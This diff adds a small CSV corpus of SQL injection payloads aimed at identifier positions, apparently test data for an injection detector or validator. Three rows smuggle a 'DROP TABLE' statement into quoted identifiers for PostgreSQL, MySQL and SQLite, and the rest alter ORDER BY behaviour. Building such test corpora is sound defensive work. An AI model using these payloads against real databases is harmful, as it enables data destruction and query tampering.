@@ -1,0 +1,8 @@
+id,class,dialect,technique,payload,expected_effect,source_id
+IDENT-SRC-001,identifier_sourced,generic,order-by,"1 ASC --","reverses or locks sort order in ORDER BY position",portswigger_sqli_orderby
+IDENT-SRC-002,identifier_sourced,generic,order-by,"1 DESC --","reverses sort order in ORDER BY position",portswigger_sqli_orderby
+IDENT-SRC-003,identifier_sourced,generic,comment,"id/**/DESC","inline comment token split in identifier position",constructed_from_patt_sqli
+IDENT-SRC-004,identifier_sourced,generic,subquery,"(CASE WHEN (1=1) THEN id ELSE name END)","conditional expression in column/ORDER BY position",constructed_from_portswigger
+IDENT-SRC-005,identifier_sourced,postgresql,quote-breaking,"a"" (x int); DROP TABLE sec_users;--","double-quoted PostgreSQL identifier breakout",constructed_from_patt_postgres
+IDENT-SRC-006,identifier_sourced,mysql,quote-breaking,"a` (x int); DROP TABLE sec_users;--","backtick-quoted MySQL identifier breakout",constructed_from_patt_mysql
+IDENT-SRC-007,identifier_sourced,sqlite,quote-breaking,"a] (x int); DROP TABLE sec_users;--","bracket-quoted SQLite identifier breakout",constructed_from_patt_sqlite
